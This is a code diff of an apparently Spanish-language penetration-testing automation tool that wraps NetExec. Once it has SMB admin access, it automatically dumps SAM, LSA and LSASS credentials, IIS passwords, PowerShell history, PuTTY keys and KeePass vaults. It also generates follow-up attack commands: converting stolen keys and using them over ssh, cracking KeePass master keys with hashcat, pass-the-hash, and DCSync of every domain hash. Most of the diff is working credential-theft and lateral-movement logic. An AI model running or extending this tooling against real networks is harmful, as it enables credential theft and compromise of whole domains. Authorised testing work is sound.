+        _add_gap(res, "LSASS (lsassy) NO comprobado: el comando superó el timeout de 180s")
     for user, secret, cred_is_hash in lsassy_creds:
         if cred_is_hash:
             _ls_f = (f"LSASS: hash de sesión activa — «{user}»: {secret}   # pass-the-hash o crackeo offline")
@@ -18515,6 +18730,8 @@ def _dump_iis(res, base_cmd, shown_base, ip, p, pool):
     _step(res, shown_base + " -M iis", bool(iis_creds), safe_out4,
           note="Pwn3d! por SMB → credenciales en claro de los Application Pools de IIS (appcmd.exe), "
                "si el equipo tiene IIS instalado (ejecuta appcmd.exe vía PowerShell en el host)")
+    if rc4 is None:   # NXC-5: timeout ≠ "sin IIS/sin credenciales"
+        _add_gap(res, "IIS (Application Pools) NO comprobado: el comando superó el timeout de 60s")
     for user, secret in iis_creds:
         if secret:
             _iis_f = (f"IIS: credencial en TEXTO CLARO de un Application Pool — «{user}:{secret}»   "
@@ -18591,9 +18808,17 @@ def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
             _psh_f = (f"PowerShell history ({path}): palabras sensibles [{', '.join(kws)}] — "
                 "revisa la salida cruda del paso para ver las líneas completas")
             res["findings"].append(("alta", _psh_f))
+            # NXC-14c: el módulo (powershell_history.py v1.5.1) NO descarga el fichero a tu
+            # máquina por defecto: lo lee del objetivo e imprime cada línea directamente en la
+            # salida (highlight) — 'path' es una ruta REMOTA (C:\...). Un 'grep ... {path}' local
+            # intentaba abrir esa ruta de Windows como si existiera en tu disco: nunca funciona.
+            # Las líneas YA están en la salida cruda del paso; para tenerlas en un fichero local
+            # grepeable hay que repetir el módulo con su opción EXPORT=true (no es un flag nuevo
+            # de palantir, es '-o' del propio módulo nxc).
             _attach_cmd(res, _psh_f, [
-                "grep -iE 'password|passwd| -p |convertto-securestring|net user|ssh |token|apikey|-AsPlainText' "
-                f"{path}   # las líneas con credenciales ya están en la salida capturada: léelas (ConsoleHost_history.txt)"])
+                shown_base + " -M powershell_history -o EXPORT=true   "
+                "# vuelca el historial a ~/.nxc/modules/powershell_history/ (el módulo NO lo descarga por defecto: "
+                "un grep contra la ruta remota de arriba no encuentra nada en tu máquina)"])
     # veeam
     vcreds = _parse_veeam(per5["veeam"])
     for user, pw, desc in vcreds:
@@ -18642,27 +18867,50 @@ def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
             f"(proxy {_pp_host}) — no es una clave SSH: reutilízalas contra ese proxy/servicios internos"))
     if psess:
         _loot_hit = True
-        _pu_name, _pu_host = psess[0][0], psess[0][1]
+        # NXC-14a: la clave que descarga el módulo es PuTTY (PPK), NO OpenSSH — ssh la rechaza tal
+        # cual, hace falta puttygen antes. Y 'Sessionname' es solo la etiqueta que el usuario le
+        # puso a la sesión en PuTTY, NO su usuario de login remoto (antes se usaba como tal).
+        _pu_sess, _pu_host, _pu_proto, _pu_owner, _pu_local = psess[0]
+        _pu_hostonly, _, _pu_port = _pu_host.partition(":")
         _pu_f = (f"PuTTY: {len(psess)} sesión(es) con clave privada SSH descargada(s) a tu máquina — "
-            + ", ".join(f"{n}@{h}" for n, h, _ in psess[:5])
-            + (" …" if len(psess) > 5 else "")
-            + " (probar con 'ssh -i <ruta-local>' contra el host de cada sesión)")
+            + ", ".join(f"{s}@{h} (perfil Windows: {o})" for s, h, _p, o, _l in psess[:5])
+            + (" …" if len(psess) > 5 else ""))
         res["findings"].append(("alta", _pu_f))
         _attach_cmd(res, _pu_f, [
-            f"ssh -i <ruta-local-clave-{_pu_name}> {_pu_name}@{_pu_host or '<host-de-la-sesión>'}"
-            "   # clave privada PuTTY ya descargada: úsala contra el host de esa sesión (chmod 600 primero)"])
+            f"puttygen {shlex.quote(_pu_local or '<ruta-local-.sec>')} -O private-openssh -o {shlex.quote(_pu_sess)}.pem && chmod 600 {shlex.quote(_pu_sess)}.pem"
+            "   # la clave que baja nxc es formato PuTTY (PPK), no OpenSSH: hay que convertirla antes\n"
+            f"ssh -i {shlex.quote(_pu_sess)}.pem -p {_pu_port or '22'} <USUARIO-remoto-desconocido>@{_pu_hostonly}"
+            "   # 'Sessionname' es la etiqueta PuTTY, no el usuario remoto — pruébalo con el perfil Windows dueño de la sesión y variantes típicas"])
     # keepass_discover: proceso encontrado = precondición de keepass_trigger (paso MANUAL)
     kp = _parse_keepass_discover(per5["keepass_discover"])
     kp_running = bool(kp["processes"])
     if kp["files"]:
         _loot_hit = True
-        _kpf0 = next((f for f in kp["files"] if f.lower().endswith(".kdbx")), kp["files"][0])
-        _kp_files_f = (f"KeePass: {len(kp['files'])} fichero(s) encontrado(s) (KDBX/config) — "
+        # NXC-7: keepass2john corre LOCAL, no contra la ruta del objetivo — y solo tiene sentido
+        # sobre el .kdbx (la base cifrada); KeePass.exe/KeePass.config.xml no son crackeables.
+        # Antes, sin ningún .kdbx en la lista, se cogía el PRIMER fichero (normalmente
+        # KeePass.exe) y se sugería el comando igual, que no hace nada útil.
+        _kdbx_files = [f for f in kp["files"] if f.lower().endswith(".kdbx")]
+        _kp_files_f = (f"KeePass: {len(kp['files'])} fichero(s) encontrado(s) (KDBX/config/ejecutable) — "
             + ", ".join(kp["files"][:3]) + (" …" if len(kp["files"]) > 3 else ""))
         res["findings"].append(("alta", _kp_files_f))
-        _attach_cmd(res, _kp_files_f, [
-            f"keepass2john {_kpf0} > kp.hash && hashcat -m 13400 kp.hash /usr/share/wordlists/rockyou.txt"
-            "   # descarga el .kdbx y crackea la clave maestra offline (si no hay keyfile/Windows-account)"])
+        if _kdbx_files:
+            _kpf0 = _kdbx_files[0]
+            _kpf0_m = re.match(r"^([A-Za-z]):\\(.+)$", _kpf0)
+            # Nombre LOCAL del fichero (destino de la descarga y argumento de keepass2john): el
+            # basename de una ruta WINDOWS. Path(...).name NO sirve aquí (en Linux no parte por
+            # '\'), así que se corta por '\' o '/' a mano — si no, el fichero local se llamaría
+            # 'C:\Users\…\boveda.kdbx' entero, con backslashes.
+            _kpf0_local = re.split(r"[\\/]", _kpf0)[-1]
+            if _kpf0_m:
+                _kp_share, _kp_rel = _kpf0_m.group(1).upper() + "$", _kpf0_m.group(2)
+                _kp_get = f"{shown_base} --share {_kp_share} --get-file {shlex.quote(_kp_rel)} {shlex.quote(_kpf0_local)}   # descarga el .kdbx (keepass2john corre LOCAL, no contra la ruta del objetivo)\n"
+            else:
+                _kp_get = ""   # ruta sin letra de unidad reconocible: el operador ajusta el --share a mano
+            _attach_cmd(res, _kp_files_f, [
+                _kp_get
+                + f"keepass2john {shlex.quote(_kpf0_local)} > kp.hash && hashcat -m 13400 kp.hash /usr/share/wordlists/rockyou.txt"
+                "   # crackea la clave maestra offline (si no hay keyfile/Windows-account)"])
     if kp_running:
         _loot_hit = True
         proc_users = sorted({pu for _, _, pu in kp["processes"]})
@@ -18678,6 +18926,15 @@ def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
             "revisa 'nxc smb <ip> -u U -p P -M keepass_trigger -o ACTION=CLEAN' para deshacer"])
     # Resumen del paso (actualiza el _step de arriba sin volverlo a añadir)
     res["steps"][-1]["ok"] = _loot_hit
+    if rc5 is None:   # NXC-5: timeout del lote entero → "sin botín" NO es lo mismo que "no se vio"
+        _add_gap(res, "cofres de credenciales (lote gpp_autologin/winlogon/eventlog/…) NO comprobados: timeout de 240s")
+    elif "Exception while calling proto_flow()" in out5:
+        # NXC-5: connection.py/call_modules() (nxc v1.5.1) NO tiene try/except por módulo — una
+        # excepción en CUALQUIERA de ellos aborta TODO el resto del lote (y el propio disconnect)
+        # sin avisar por módulo: el informe solo vería "sin hallazgo" en los que venían después,
+        # indistinguible de "no había nada". Se avisa UNA vez, sin intentar adivinar cuáles.
+        _add_gap(res, "cofres de credenciales (lote gpp_autologin/winlogon/eventlog/…) NO comprobados del todo: "
+                      "una excepción abortó el lote a mitad (nxc no aísla módulos entre sí; ver salida cruda del paso)")
 
 
 def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
@@ -18701,9 +18958,15 @@ def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
     ppl = _parse_runasppl(per6["runasppl"])
     if ppl is True:
         _det_hit = True
+        # NXC-14b: nanodump/handlekatz/procdump abren el proceso lsass.exe igual que lsassy — RunAsPPL
+        # bloquea TAMBIÉN el acceso por defecto a estas 3 (ninguna trae en nxc un bypass de PPL
+        # activado), así que sugerirlas como "la alternativa" sin más era optimista. SAM/LSA/DPAPI
+        # (ya volcados arriba por este mismo lote) NO tocan el proceso lsass.exe — leen del registro
+        # (SAM/LSA secrets) o de ficheros del perfil (DPAPI) — y SÍ funcionan con RunAsPPL activo.
         _ppl_txt = ("Host con LSA en modo protegido (RunAsPPL=1) — lsassy/Mimikatz estándar fallan "
-                    "limpio (Credential Guard-like). Alternativas conocidas (sueltan binario, más ruidosas que lsassy): "
-                    "nanodump/handlekatz/procdump — palantir no las encadena (dejan artefactos)")
+                    "limpio (Credential Guard-like); nanodump/handlekatz/procdump TAMBIÉN pueden fallar "
+                    "(ninguna trae activado un bypass de PPL por defecto) — lo que SÍ sigue funcionando "
+                    "con RunAsPPL son los volcados SAM/LSA/DPAPI de este mismo lote (no tocan lsass.exe)")
         res["findings"].append(("media", _ppl_txt))
         _ppl_sec_url = shlex.quote(p) if SHOW_SECRETS else "***"
         _ppl_auth = (f"-u {shlex.quote(u)} -H {_ppl_sec_url}" if is_hash
@@ -18828,10 +19091,15 @@ def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
                 "impacket-secretsdump -just-dc '<DOMINIO>/MSOL_xxxxxx:<pass>'@<DC_IP>   "
                 "# la cuenta MSOL_ de sincronización tiene derechos de DCSync → vuelca TODOS los hashes del dominio (game over)"])
     res["steps"][-1]["ok"] = _det_hit
+    if rc6 is None:   # NXC-5: timeout del lote entero → "sin hallazgo" NO es lo mismo que "no se vio"
+        _add_gap(res, "detección de postura (lote runasppl/bitlocker/uac/…) NO comprobada: timeout de 240s")
+    elif "Exception while calling proto_flow()" in out6:   # ver nota igual en _dump_creds_batch1 (NXC-5)
+        _add_gap(res, "detección de postura (lote runasppl/bitlocker/uac/…) NO comprobada del todo: "
+                      "una excepción abortó el lote a mitad (nxc no aísla módulos entre sí; ver salida cruda del paso)")
 
 
 def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_hash=False, pool=None,
-                   domain=None):
+                   domain=None, use_krb=False, dc_host=None):
     """Tras un Pwn3d! confirmado por SMB (Fase 5d), encadena automáticamente un volcado de
     SAM (hashes de cuentas locales), LSA secrets (claves DPAPI, NL$KM, credenciales de
     servicio en texto claro) y memoria de lsass.exe (-M lsassy: credenciales de CUALQUIER
@@ -18850,7 +19118,16 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
     un proceso nxc NUEVO (no comparte estado con el login que acaba de confirmar Pwn3d!), así
     que sin '-d' puede fallar con STATUS_LOGON_FAILURE la MISMA credencial que segundos antes
     validó como admin. Se ignora si local_auth ya está activo (nxc fuerza domain=hostname
-    igual, ver _nxc_bulk)."""
+    igual, ver _nxc_bulk).
+
+    `use_krb`/`dc_host` (NXC-1): el Pwn3d! que disparó esta función puede haber llegado SOLO
+    por Kerberos (NTLM restringido/deshabilitado en el DC, ver _kerberos_fallback) — este
+    proceso nxc es NUEVO y, sin '-k', los 6 volcados de abajo (--sam/--lsa/-M lsassy/-M iis/los
+    2 lotes) repetían el mismo rechazo (STATUS_NOT_SUPPORTED) EN SILENCIO: ok=False, 0
+    hallazgos, sin ningún hueco de cobertura — el informe se leía como "admin, pero no había
+    nada que sacar". `dc_host` no hace falta en el comando (krb5.conf ya quedó apuntando a él
+    tras _kerberos_fallback/maybe_setup_krb5; la IP sola como target YA vale, igual que en
+    _nxc_kerberos_retry_cmd) — se recibe solo por si algún next-step futuro lo necesita."""
     import tempfile
     pw_file = None
     if p and not is_hash:
@@ -18881,10 +19158,28 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
         if port and dp and port != dp:
             base_cmd += ["--port", str(port)]
             shown_base += f" --port {port}"
+        if use_krb and not local_auth:   # una cuenta local no pasa por Kerberos
+            base_cmd.append("-k")
+            shown_base += " -k"
 
-        _dump_sam(res, base_cmd, shown_base, ip, p, pool)
+        login_ok = _dump_sam(res, base_cmd, shown_base, ip, p, pool)
+        if login_ok is None:
+            # NXC-5: --sam agotó su timeout (no es un rechazo de credencial) — _dump_sam ya dejó el
+            # hueco de cobertura con el motivo real; no seguimos la cadena (la conexión viene
+            # degradada y los 5 volcados siguientes agotarían su timeout igual) ni repetimos el aviso.
+            return
+        if not login_ok:
+            # NXC-1/NXC-5: el login de ESTE proceso nxc fue RECHAZADO (p. ej. STATUS_NOT_SUPPORTED con
+            # NTLM restringido y el '-k' de arriba sin aplicar porque local_auth=True, o cualquier otro
+            # rechazo) — no tiene sentido seguir la cadena entera para acabar con 5 rechazos más
+            # idénticos; se deja constancia explícita en vez del silencio de antes.
+            res["findings"].append(("info",
+                f"SMB: Pwn3d! confirmado, pero el volcado SAM/LSA/LSASS/IIS/loot NO se pudo comprobar — "
+                f"«{u}» no pudo autenticar en este volcado (revisa la salida cruda del paso '--sam' arriba)"))
+            _add_gap(res, "volcado SAM/LSA/LSASS/IIS/loot NO comprobado: login rechazado en el volcado")
+            return
         _dump_lsa(res, base_cmd, shown_base, ip, p, pool)
-        _dump_lsassy(res, base_cmd, shown_base, ip, p, pool)
+        _dump_lsassy(res, base_cmd, shown_base, ip, p, pool, use_krb=use_krb)
         _dump_iis(res, base_cmd, shown_base, ip, p, pool)
         _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool)
         _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash)
@@ -22719,7 +23014,8 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                                                                   domain=domain, dc_host=dc_host)])
                     if np == "smb":
                         _guarded(f"volcado SMB con «{u}»", base, _dump_sam_lsa, res, nxc, ip, u, secret, port, dp,
-                                 local_auth=local_auth, is_hash=ch, pool=cred_pool, domain=domain)
+                                 local_auth=local_auth, is_hash=ch, pool=cred_pool, domain=domain,
+                                 use_krb=use_krb, dc_host=dc_host)
                 else:
                     _reusecred_f = f"{np.upper()}: credencial reutilizada VÁLIDA — «{cred_disp}»"
                     res["findings"].append(("alta", _reusecred_f))
@@ -23168,7 +23464,8 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                                                              domain=enum_dom, dc_host=dc_host)])
                 if np == "smb":
                     _guarded(f"volcado SMB con «{u}»", base, _dump_sam_lsa, res, nxc, ip, u, p, port, dp,
-                             local_auth=local_auth, is_hash=h, pool=cred_pool, domain=cred_dom)
+                             local_auth=local_auth, is_hash=h, pool=cred_pool, domain=cred_dom,
+                             use_krb=use_krb, dc_host=dc_host)
             elif ok:
                 _provcred_f = f"{np.upper()}: credencial aportada válida — «{masked}»"
                 res["findings"].append(("alta", _provcred_f))
